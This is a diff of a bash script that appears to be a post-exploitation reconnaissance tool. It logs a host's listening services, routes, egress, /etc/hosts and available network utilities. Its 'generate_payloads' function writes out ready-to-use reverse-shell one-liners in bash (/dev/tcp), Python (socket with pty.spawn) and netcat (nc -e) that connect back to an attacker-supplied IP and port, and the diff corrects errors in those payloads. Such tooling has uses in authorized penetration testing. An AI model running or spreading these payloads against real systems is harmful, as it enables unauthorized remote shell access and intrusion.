@@ -1,13 +1,15 @@
 #! /bin/bash
 
-LOG_PATH="/tmp/.leap_logs/network.txt"
+LOG_PATH="$LOG_DIR/network.txt"
 
 get_internal_services(){
+	echo -e "${YELLOW}[+] Enumerating Internal Services...${RESET}"
 	echo -e "\n[+] Internal Listening Services" >> "$LOG_PATH"
 	ss -tulpn >> "$LOG_PATH"
 }
 
 get_network_topology(){
+	echo -e "${YELLOW}[+] Gathering Network Topology...${RESET}"
 	echo -e "\n[+] Network Interfaces & Routing" >> "$LOG_PATH"
 	ip addr 2>/dev/null >> "$LOG_PATH"
 	ip route 2>/dev/null >> "$LOG_PATH"
@@ -18,24 +20,26 @@ get_network_topology(){
 }
 
 generate_payloads(){
-	local attacker_ip="[10.10.10.10]" #You IP Address
-	local attacker_port="4444"
-
+	echo -e "${YELLOW}[+] Generating Payloads...${RESET}"
 	echo -e "\n[+] Ready to Use Payloads" >> "$LOG_PATH"
-	echo "Bash: bash -i >& /dev/tcp/$attacker_ip/$attacker_port 0>&1" >> "$LOG_PATH"
-	echo "Python: python3 -c 'import socket,os,pty;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect((\"$attacker_ip\"$attacker_port));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.filename(),2); pty.spawn(\"/bin/bash\")'" >> "$LOG_PATH"
-	echo "NC: nc -e /bin/bash $attacker_ip $attacker_port" >> "$LOG_PATH"
+	echo "Bash: bash -i >& /dev/tcp/$ATTACKER_IP/$ATTACKER_PORT 0>&1" >> "$LOG_PATH"
+	echo "Python: python3 -c 'import socket,os,pty;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect((\"$ATTACKER_IP\",$ATTACKER_PORT));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2); pty.spawn(\"/bin/bash\")'" >> "$LOG_PATH"
+	echo "NC: nc -e /bin/bash $ATTACKER_IP $ATTACKER_PORT" >> "$LOG_PATH"
 }
-check_egress(){	echo -e "\n[+] Egress Testing" >> "$LOG_PATH"
-	timeout 2 bash -c "</dev/tcp/8.8.8.8/53" 2>/dev/null && echo "OUTBOUNF: DNS(53) Open" >> "$LOG_PATH" || echo "OUTBOUND: DNS(53) Closed" >> "$LOG_PATH"
+check_egress(){
+	echo -e "${YELLOW}[+] Running Egress Tests...${RESET}"
+	echo -e "\n[+] Egress Testing" >> "$LOG_PATH"
+	timeout 2 bash -c "</dev/tcp/8.8.8.8/53" 2>/dev/null && echo "OUTBOUND: DNS(53) Open" >> "$LOG_PATH" || echo "OUTBOUND: DNS(53) Closed" >> "$LOG_PATH"
 }
 
 hard_coded_ips(){
+	echo -e "${YELLOW}[+] Cross-referencing Hard Coded IPs...${RESET}"
 	echo -e "\n[+] Hard Coded  IPs Check" >> "$LOG_PATH"
 	cat /etc/hosts >> "$LOG_PATH"
 }
 
 check_tools(){
+	echo -e "${YELLOW}[+] Looking for Living off the Land Tools...${RESET}"
 	echo -e "\n[+] Living off the Land Tools" >> "$LOG_PATH"
 	for tool in curl wget nc ncat socat python3 scp ftp; do
 		if command -v $tool >/dev/null; then
@@ -43,4 +47,11 @@ check_tools(){
 		fi
 	done
 }
+
+get_internal_services
+get_network_topology
+check_egress
+hard_coded_ips
+check_tools
+generate_payloads
 
